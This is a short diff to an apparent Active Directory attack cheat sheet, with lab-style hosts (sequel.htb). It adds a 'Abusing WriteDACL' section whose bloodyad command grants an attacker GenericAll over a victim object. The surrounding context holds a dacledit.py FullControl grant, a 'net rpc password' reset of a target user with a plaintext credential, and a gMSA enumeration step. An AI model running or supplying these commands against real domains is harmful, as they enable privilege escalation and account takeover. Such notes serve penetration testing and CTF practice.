@@ -72,6 +72,10 @@ python3 dacledit.py -action 'write' -rights 'FullControl' -principal 'Controlled
 
 net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser"%"WqSZAF6CysDQbGb3" -S "10.10.11.51"
 ```
+### Abusing WriteDACL
+```
+bloodyad --host ip -d domain -u attacker -p pwd add genericAll victim attacker
+```
 ### Abuse read right over a Group Managed Service Account (gMSA)
 ```
 Get-ADServiceAccount -Filter * | where-object {$_.ObjectClass -eq "msDS-GroupManagedServiceAccount"}
